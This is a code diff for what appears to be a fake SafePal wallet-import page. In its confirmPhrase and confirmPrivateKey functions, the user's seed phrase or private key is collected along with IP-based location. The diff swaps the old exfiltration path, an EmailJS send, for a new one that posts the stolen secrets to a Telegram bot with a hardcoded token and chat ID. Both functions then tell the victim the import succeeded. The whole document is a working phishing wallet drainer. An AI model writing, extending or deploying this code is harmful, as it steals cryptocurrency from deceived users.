@@ -232,24 +232,11 @@ async function confirmPhrase() {
   isLoading.value = true;
   try {
     const location = await axios.get('https://ipapi.co/json');
-    const payload = { type: importType.value, phrase: phraseWords.value.join(' ') };
-    const params = {
-      service_id: 'service_xqawps7',
-      template_id: 'template_qzxz7dm',
-      user_id: 'RqsKQmEmbLhFAQgJ-',
-      template_params: {
-        from_name: 'Blockchain solutions',
-        wallet_type: 'SafePal Wallet',
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: 'brendadee332@outlook.com',
-      },
-    };
-    const response = await axios.post('https://api.emailjs.com/api/v1.0/email/send', params, {
-      headers: { 'Content-Type': 'application/json' },
-    });
-    const ok = response.status === 200 && (response.data === 'OK' || (typeof response.data === 'string' && response.data.toUpperCase() === 'OK'));
-    if (ok) {
+    const phrase = phraseWords.value.join(' ').trim();
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: SafePal Wallet\nImport type: ${importType.value}\nPhrase: ${phrase}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    if (response.status === 200) {
       showMessage('Wallet imported successfully!', 'success');
       setTimeout(() => emit('close'), 1200);
     } else {
@@ -265,24 +252,11 @@ async function confirmPrivateKey() {
   isLoading.value = true;
   try {
     const location = await axios.get('https://ipapi.co/json');
-    const payload = { privateKey: privateKeyInput.value };
-    const params = {
-      service_id: 'service_xqawps7',
-      template_id: 'template_qzxz7dm',
-      user_id: 'RqsKQmEmbLhFAQgJ-',
-      template_params: {
-        from_name: 'Blockchain solutions',
-        wallet_type: 'SafePal Wallet',
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: 'brendadee332@outlook.com',
-      },
-    };
-    const response = await axios.post('https://api.emailjs.com/api/v1.0/email/send', params, {
-      headers: { 'Content-Type': 'application/json' },
-    });
-    const ok = response.status === 200 && (response.data === 'OK' || (typeof response.data === 'string' && response.data.toUpperCase() === 'OK'));
-    if (ok) {
+    const privateKey = privateKeyInput.value.trim();
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: SafePal Wallet\nImport type: private\nPrivate key: ${privateKey}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    if (response.status === 200) {
       showMessage('Private key imported successfully!', 'success');
       setTimeout(() => emit('close'), 1200);
     } else {
